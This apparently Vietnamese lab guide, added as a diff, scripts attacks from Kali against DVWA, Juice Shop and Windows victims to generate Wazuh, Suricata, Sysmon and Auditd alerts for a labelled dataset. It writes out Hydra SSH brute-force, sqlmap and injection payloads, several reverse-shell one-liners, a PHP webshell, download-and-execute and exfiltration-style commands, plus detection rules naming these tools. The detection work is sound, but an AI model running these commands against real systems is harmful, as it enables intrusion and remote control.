@@ -1,0 +1,281 @@
+Chiến lược tổng thể & Phân bổ mẫu
+
+Để đạt được 90–120 mẫu trong thời gian ngắn, chiến lược là chạy song song các kịch bản có tính "ồn ào" cao (brute-force, scan, command injection) từ Kali, trong khi đồng thời kích hoạt các hành vi đáng ngờ trên Victim Linux và Victim Windows. Mỗi nhóm kịch bản được thiết kế để sinh ra nhiều alert thuộc các rule.id khác nhau, tránh bị giới hạn 12–15 mẫu/rule.
+Nhóm cảnh báo	Nguồn (Sensor)	Kịch bản chính	Ước tính số mẫu
+Suricata (Mạng/Web)	pfSense (Remote Syslog)	Nmap scan, SQLi, XSS, Command Injection vào DVWA/Juice Shop	30–40
+SSH / Auth	Wazuh Agent (Linux)	Hydra brute-force SSH vào Victim Linux	15–20
+Auditd (Linux)	Auditd (execve) trên Victim Linux	Reverse shell, privilege escalation, suspicious commands	15–20
+FIM (Linux/Windows)	Wazuh FIM realtime	Tạo/sửa file trong /tmp, /var/www (Linux) và Downloads, Desktop (Windows)	20–25
+Sysmon (Windows)	Sysmon (Event ID 1, 3, 11, 22)	PowerShell mã hóa Base64, DNS query đáng ngờ, tạo file thực thi	15–20
+🐉 Phần 1: Kịch bản trên Kali Linux (Attacker)
+
+Chạy các lệnh sau từ máy Kali (192.168.63.0/24) hướng vào Victim Linux (192.168.214.10) và Victim Windows (192.168.45.17).
+1.1. Quét cổng & Dò tìm dịch vụ (Suricata)
+bash
+
+# Quét SYN và nhận diện dịch vụ vào Victim Linux (DVWA/Juice Shop)
+nmap -sS -sV -p- 192.168.214.10
+
+# Quét UDP và các cổng phổ biến vào Victim Windows
+nmap -sU -p 53,123,161 192.168.45.17
+nmap -sS -A 192.168.45.17
+
+    Cơ chế kích hoạt: Suricata sẽ phát hiện các mẫu scan (Nmap User-Agent, SYN scan, UDP scan). Wazuh nhận log qua syslog và rule Suricata mặc định (86601) có level 3. Để đạt level >= 6, bạn cần có custom rule (ví dụ: rule 303010 level 6 cho "Network scan detected") hoặc rule 100200/100201 level 12 cho Nmap. Nếu chưa có, hãy thêm custom rule trên Wazuh Manager (xem Phần 4).
+
+1.2. Tấn công Brute-force SSH (Auth)
+bash
+
+# Sử dụng Hydra để brute-force SSH vào Victim Linux (ví dụ user: victim)
+hydra -l victim -P /usr/share/wordlists/rockyou.txt ssh://192.168.214.10 -t 4 -V
+
+    Cơ chế kích hoạt: Wazuh rule 5712 (level 10) sẽ kích hoạt khi có 8 lần đăng nhập thất bại trong 120 giây từ cùng một IP. Rule 5763 (level 10, auth failed) cũng sẽ bắn liên tục. Điều này đảm bảo vượt ngưỡng level 6.
+
+1.3. Tấn công Web (DVWA / Juice Shop) – Suricata + Auditd
+bash
+
+# SQL Injection (Error-based & Union-based) vào DVWA
+sqlmap -u "http://192.168.214.10/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" --cookie="PHPSESSID=...; security=low" --batch --dbs
+
+# XSS (Cross-Site Scripting) vào DVWA
+# Gửi payload XSS qua Burp Suite hoặc curl (nếu có endpoint reflect)
+curl "http://192.168.214.10/dvwa/vulnerabilities/xss_r/?name=<script>alert('XSS')</script>"
+
+# Command Injection vào DVWA (Low security)
+curl "http://192.168.214.10/dvwa/vulnerabilities/exec/?ip=127.0.0.1;id"
+
+# Tấn công vào Juice Shop (SQLi, XSS, v.v.)
+# Ví dụ: SQLi trên endpoint tìm kiếm
+curl "http://192.168.214.10:3000/rest/products/search?q=')) UNION SELECT * FROM Users--"
+
+    Cơ chế kích hoạt: Suricata (rule 86601) sẽ phát hiện các payload SQLi/XSS/Command Injection. Auditd trên Victim Linux sẽ ghi nhận tiến trình www-data thực thi các lệnh lạ (ví dụ: sh -c "id"), kích hoạt rule Auditd (level 12 nếu có custom rule 100210).
+
+    Lưu ý: Các alert Suricata cần được map lên level >= 6 thông qua custom rule (xem Phần 4).
+
+1.4. Kích hoạt FIM trên Victim Linux từ xa (nếu có SSH)
+bash
+
+# Nếu đã brute-force thành công hoặc có credential, tạo file trong /tmp để kích hoạt FIM
+ssh victim@192.168.214.10 "echo 'malicious' > /tmp/backdoor.sh && chmod +x /tmp/backdoor.sh"
+
+    Cơ chế kích hoạt: Wazuh FIM realtime trên /tmp sẽ phát hiện file mới và tính hash SHA256, sinh alert level 6+.
+
+🐧 Phần 2: Kịch bản trên Victim Linux (DMZ - 192.168.214.10)
+
+Chạy các lệnh sau trực tiếp trên máy Victim Linux (hoặc qua SSH nếu đã có quyền) để kích hoạt Auditd, FIM và các rule liên quan.
+2.1. Auditd – Reverse Shell & Lệnh đáng ngờ
+bash
+
+# Tạo reverse shell đơn giản (kết nối ngược về Kali - giả lập)
+# Trên Kali, lắng nghe trước: nc -lvnp 4444
+bash -i >& /dev/tcp/192.168.63.100/4444 0>&1
+
+# Sử dụng Python để tạo reverse shell (nếu bash không được)
+python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("192.168.63.100",4444));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
+
+# Các lệnh "red" (đáng ngờ) để kích hoạt rule Auditd level 12
+ncat -e /bin/bash 192.168.63.100 4445
+socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:192.168.63.100:4446
+
+    Cơ chế kích hoạt: Auditd giám sát execve với key wazuh_exec. Custom rule 100210 (level 12, "Highly Suspicious Command executed") sẽ bắn khi phát hiện các lệnh như nc, bash -i, python -c, socat. Rule 80792 (level 3) là parent rule, nhưng rule 100210 mới đạt level >= 6.
+
+2.2. Auditd – Leo thang đặc quyền (Privilege Escalation)
+bash
+
+# Thử sudo với user không có quyền (tạo sudo failure)
+sudo -l
+sudo cat /etc/shadow
+
+# Tạo user mới (hành vi persistence / privilege escalation)
+sudo useradd -m -s /bin/bash hacker
+sudo passwd hacker
+
+# Thay đổi quyền file nhạy cảm
+sudo chmod 777 /etc/passwd
+
+    Cơ chế kích hoạt: Rule 5404 (level 10, "Three failed sudo attempts") sẽ bắn nếu bạn nhập sai mật khẩu sudo 3 lần. Các hành vi useradd, chmod cũng được Auditd ghi lại và có thể kích hoạt rule level 6+ nếu có custom rule.
+
+2.3. FIM – Tạo/Sửa file trong thư mục được giám sát
+bash
+
+# Tạo file mới trong /tmp (FIM realtime)
+echo "<?php system($_GET['cmd']); ?>" > /tmp/shell.php
+
+# Sửa file trong /var/www (nếu có quyền ghi, ví dụ thư mục upload của DVWA)
+echo "webshell" > /var/www/html/dvwa/hackable/uploads/test.php
+
+# Thay đổi nội dung file cấu hình (nếu có quyền)
+echo "# malicious config" >> /etc/passwd
+
+    Cơ chế kích hoạt: Wazuh FIM realtime trên /tmp và /var/www sẽ phát hiện file mới/sửa đổi, tính hash SHA256 và sinh alert. Rule FIM mặc định thường có level 6+ khi có hash (tùy cấu hình, nhưng điều kiện lọc của bạn chấp nhận FIM có hash).
+
+2.4. DNS Query đáng ngờ (nếu Suricata trên Victim Linux)
+bash
+
+# Truy vấn domain C2 giả lập (ví dụ: lopppooole.xyz - domain trong tài liệu Wazuh)
+dig lopppooole.xyz
+
+# Hoặc dùng curl để resolve
+curl -s http://lopppooole.xyz
+
+    Cơ chế kích hoạt: Suricata ghi log DNS (event_type: dns) và Wazuh có rule DNS (86603). Tuy nhiên, để đạt level >= 6, cần custom rule map severity hoặc rule phát hiện domain độc hại (ví dụ rule 100074 level 15 nếu domain nằm trong threat intel).
+
+🪟 Phần 3: Kịch bản trên Victim Windows 10 (Client Net - 192.168.45.17)
+
+Chạy các lệnh sau trong PowerShell với quyền Administrator trên máy Windows.
+3.1. Sysmon – PowerShell mã hóa Base64 (Encoded Command)
+powershell
+
+# Tạo một payload đơn giản và mã hóa Base64
+$command = "Write-Host 'Malicious PowerShell Executed'"
+$bytes = [System.Text.Encoding]::Unicode.GetBytes($command)
+$encoded = [Convert]::ToBase64String($bytes)
+
+# Thực thi PowerShell với -EncodedCommand (kích hoạt Sysmon Event ID 1)
+powershell.exe -EncodedCommand $encoded
+
+# Hoặc chạy trực tiếp một lệnh mã hóa cứng (ví dụ in ra thông báo)
+powershell.exe -EncodedCommand VwByAGkAdABlAC0ASABvAHMAdAAgACcATQBhAGwAaQBjAGkAbwB1AHMAJwA=
+
+    Cơ chế kích hoạt: Sysmon Event ID 1 (Process Create) ghi lại powershell.exe với tham số -EncodedCommand. Wazuh rule 92057 (level 12, "PowerShell spawned PowerShell with base64 command") hoặc 91809 (level 10, "Base64 decoding in script") sẽ kích hoạt. Đây là các alert có level rất cao, phù hợp với TRUE_POSITIVE.
+
+3.2. Sysmon – Tải xuống & Thực thi Payload (Download & Execute)
+powershell
+
+# Tải một file thực thi từ Internet (sử dụng Invoke-WebRequest)
+Invoke-WebRequest -Uri "http://192.168.63.100/malware.exe" -OutFile "$env:TEMP\malware.exe"
+
+# Thực thi file vừa tải (kích hoạt Sysmon Event ID 1 và 11)
+& "$env:TEMP\malware.exe"
+
+# Sử dụng certutil để decode một file Base64 (hành vi thường bị phát hiện)
+certutil -decode "$env:TEMP\encoded.txt" "$env:TEMP\decoded.exe"
+
+    Cơ chế kích hoạt: Sysmon Event ID 1 (Process Create) và Event ID 11 (File Create) sẽ ghi lại các hành vi này. Wazuh rule 92203 (level 6, "Executable created by PowerShell"), 92204 (level 9, "Executable in AppData temp"), 92073 (level 6, "PowerShell running certutil decode"), 92018 (level 13, "certutil decoding a binary") sẽ bắn. Các rule này đều >= 6.
+
+3.3. Sysmon – DNS Query đến Domain đáng ngờ (Event ID 22)
+powershell
+
+# Truy vấn DNS đến các domain thường được dùng cho C2/exfiltration
+Resolve-DnsName "lopppooole.xyz"
+Resolve-DnsName "pastebin.com"
+Resolve-DnsName "discord.com"
+nslookup woonlergyplay.com
+
+    Cơ chế kích hoạt: Sysmon Event ID 22 (DNS Query) ghi lại các truy vấn. Wazuh rule 100622 (level 12) hoặc 100074 (level 15) nếu domain khớp với threat intel. Nếu không có custom rule, rule mặc định cho Sysmon Event 22 thường có level thấp (3), nhưng bạn có thể tạo custom rule để nâng level (xem Phần 4). Các domain như lopppooole.xyz đã được ghi nhận là C2 domain trong tài liệu Wazuh, nên rất dễ kích hoạt alert nếu bạn có threat intel integration.
+
+3.4. FIM – Tạo file trong thư mục được giám sát
+powershell
+
+# Tạo file trong Downloads (FIM realtime)
+"malicious content" | Out-File "$env:USERPROFILE\Downloads\backdoor.ps1"
+
+# Tạo file trong Desktop
+"malicious script" | Out-File "$env:USERPROFILE\Desktop\payload.bat"
+
+# Tạo file thực thi giả (Sysmon Event ID 11 + FIM)
+"fake exe" | Out-File "$env:USERPROFILE\Downloads\malware.exe"
+
+    Cơ chế kích hoạt: Wazuh FIM realtime trên C:\Users\victim2\Downloads và C:\Users\victim2\Desktop sẽ phát hiện file mới, tính hash SHA256 và sinh alert. Điều kiện lọc của bạn chấp nhận FIM có hash.
+
+3.5. Sysmon – Kết nối mạng đáng ngờ (Event ID 3)
+powershell
+
+# Tạo kết nối đến IP lạ (ví dụ IP của Kali)
+Test-NetConnection -ComputerName 192.168.63.100 -Port 4444
+
+# Hoặc sử dụng curl để gửi request
+curl.exe -Uri "http://192.168.63.100:8080/data" -Method POST -Body "exfil=data"
+
+    Cơ chế kích hoạt: Sysmon Event ID 3 (Network Connect) ghi lại kết nối. Wazuh có thể có rule cho Sysmon Event 3 (thường level 3), nhưng nếu kết hợp với threat intel (IP xấu) hoặc custom rule, level có thể được nâng lên >= 6.
+
+⚙️ Phần 4: Cấu hình Custom Rule (nếu cần) để đảm bảo rule.level >= 6
+
+Một số cảm biến (đặc biệt là Suricata và Sysmon DNS) có rule mặc định level thấp (3). Để đảm bảo tất cả alert đều đạt ngưỡng lọc rule.level >= 6, bạn nên thêm các custom rule sau vào /var/ossec/etc/rules/local_rules.xml trên Wazuh Manager, sau đó khởi động lại (systemctl restart wazuh-manager).
+4.1. Nâng level cho Suricata Alert
+xml
+
+<!-- Custom rule để nâng level cho các Suricata alert quan trọng -->
+<group name="suricata,custom">
+  <rule id="100300" level="6">
+    <if_sid>86601</if_sid>
+    <field name="alert.severity">1|2</field> <!-- Severity cao (1=high, 2=medium) -->
+    <description>Suricata: High severity alert - $(alert.signature)</description>
+    <mitre>
+      <id>T1190</id> <!-- Exploit Public-Facing Application -->
+    </mitre>
+  </rule>
+
+  <rule id="100301" level="10">
+    <if_sid>86601</if_sid>
+    <field name="alert.signature">ET SCAN|Nmap|sqlmap|XSS|SQL Injection</field>
+    <description>Suricata: Known attack tool/signature detected - $(alert.signature)</description>
+    <mitre>
+      <id>T1595</id> <!-- Active Scanning -->
+    </mitre>
+  </rule>
+</group>
+
+    Nguồn tham khảo: Rule 86601 là base rule level 3 cho Suricata alert. Custom rule 303010 (level 6) cho "Network scan detected" đã được cộng đồng sử dụng. Rule 100200/100201 (level 12) cho Nmap cũng là ví dụ.
+
+4.2. Nâng level cho Sysmon DNS Query (Event ID 22)
+xml
+
+<!-- Custom rule cho Sysmon DNS query đáng ngờ -->
+<group name="sysmon,windows,dns">
+  <rule id="100400" level="6">
+    <if_group>sysmon_event_22</if_group>
+    <field name="win.eventdata.queryName">lopppooole.xyz|woonlergyplay.com|malicious-domain.com</field>
+    <description>Sysmon: DNS query to known malicious domain - $(win.eventdata.queryName)</description>
+    <mitre>
+      <id>T1071.004</id> <!-- DNS -->
+    </mitre>
+  </rule>
+
+  <rule id="100401" level="10">
+    <if_group>sysmon_event_22</if_group>
+    <field name="win.eventdata.queryName">pastebin.com|discord.com|ngrok.io</field>
+    <description>Sysmon: DNS query to suspicious service - $(win.eventdata.queryName)</description>
+    <mitre>
+      <id>T1071.004</id>
+    </mitre>
+  </rule>
+</group>
+
+    Nguồn tham khảo: Sysmon Event ID 22 được ghi log bởi Sysmon. Wazuh có rule 200413 level 3 cho DNS Request, nhưng để đạt level >= 6, cần custom rule. Ví dụ rule 100622 level 12 và 100074 level 15 đã được sử dụng cho mục đích tương tự.
+
+4.3. Custom rule cho Auditd (nếu chưa có)
+xml
+
+<!-- Rule phát hiện lệnh đáng ngờ qua Auditd -->
+<group name="audit,linux">
+  <rule id="100210" level="12">
+    <if_sid>80700</if_sid> <!-- Parent rule cho auditd events -->
+    <match>execve</match>
+    <regex>nc|ncat|socat|bash -i|python -c|/dev/tcp</regex>
+    <description>Auditd: Highly suspicious command executed (possible reverse shell)</description>
+    <mitre>
+      <id>T1059</id> <!-- Command and Scripting Interpreter -->
+      <id>T1071</id> <!-- Application Layer Protocol -->
+    </mitre>
+  </rule>
+</group>
+
+    Nguồn tham khảo: Rule 100210 level 12 là ví dụ chính thức từ tài liệu Wazuh để phát hiện lệnh đáng ngờ. Rule 80792 (level 3) là parent rule cho auditd command events.
+
+📋 Tổng hợp các Rule ID dự kiến sẽ kích hoạt
+STT	Hành vi / Kịch bản	Sensor	Rule ID dự kiến	Level	Nguồn tham khảo
+1	SSH Brute-force (8 lần thất bại/120s)	Auth log	5712	10	
+2	SSH Auth Failed (liên tục)	Auth log	5763	10	
+3	Sudo thất bại 3 lần	Auth log	5404	10	
+4	Reverse shell / lệnh đáng ngờ	Auditd	100210 (custom)	12	
+5	PowerShell Base64 encoded	Sysmon EID 1	92057	12	
+6	Base64 decoding trong script	Sysmon EID 1/4104	91809	10	
+7	File thực thi do PowerShell tạo	Sysmon EID 11	92203	6	
+8	File thực thi trong AppData temp	Sysmon EID 11	92204	9	
+9	Certutil decode binary	Sysmon EID 1	92018	13	
+10	DNS query domain độc hại	Sysmon EID 22	100400 (custom)	6	
+11	DNS query dịch vụ đáng ngờ	Sysmon EID 22	100401 (custom)	10	
+12	Network scan (Nmap)	Suricata	100301 (custom)	10	
+13	SQLi / XSS / Command Injection	Suricata	100300/100301 (custom)	6/10	
+14	FIM file mới/sửa đổi (có hash)	FIM (Linux/Win)	Rule mặc định FIM	6+	
+15	Sudo thành công / PAM session	Auth log	5501	3	(có thể không đạt level 6, nhưng có thể dùng làm context)
